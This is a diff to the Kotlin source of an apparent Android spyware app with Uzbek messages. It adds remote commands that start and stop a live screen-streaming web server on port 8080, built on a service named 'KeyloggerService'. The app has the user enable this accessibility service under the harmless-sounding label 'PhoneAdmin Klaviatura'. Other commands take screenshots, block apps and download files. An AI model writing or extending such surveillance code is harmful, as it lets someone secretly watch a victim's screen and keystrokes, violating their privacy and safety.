@@ -91,6 +91,8 @@ class CommandExecutor(private val ctx: Context) {
                 "screenshot" -> captureScreen(cb)
                 "screen" -> screenStart(cb)
                 "stop_screen" -> stopScreen(cb)
+                "start_screen" -> startLiveServer(cb)
+                "stop_screen_web" -> cb(ScreenServer.stop(), null)
                 "block" -> blockApp(args, true, cb)
                 "unblock" -> blockApp(args, false, cb)
                 "download" -> download(args, cb)
@@ -153,6 +155,19 @@ class CommandExecutor(private val ctx: Context) {
             LogStore.add("CMD", "$command -> $msg\n${e.stackTrace.take(5).joinToString("\n")}")
             cb(msg, null)
         }
+    }
+
+    private fun startLiveServer(cb: (String, String?) -> Unit) {
+        val svc = KeyloggerService.instance
+        if (svc == null) {
+            cb("Accessibility xizmati yoqilmagan. Sozlamalar > Accessibility > PhoneAdmin Klaviatura ni yoqing.", null)
+            return
+        }
+        if (Build.VERSION.SDK_INT < Build.VERSION_CODES.R) {
+            cb("API 30+ (Android 11+) kerak. Eski usul uchun /screen buyrug'idan foydalaning.", null)
+            return
+        }
+        cb(ScreenServer.start(svc, 8080), null)
     }
 
     private fun powerOnScreen(): String {
@@ -468,10 +483,6 @@ class CommandExecutor(private val ctx: Context) {
         }.start()
     }
 
-    /**
-     * Android 11+ (API 30+) — AccessibilityService.takeScreenshot(), dialog yo'q.
-     * Android 10 va past — MediaProjection fallback (bir marta dialog).
-     */
     private fun captureScreen(cb: (String, String?) -> Unit) {
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.R) {
             val svc = KeyloggerService.instance
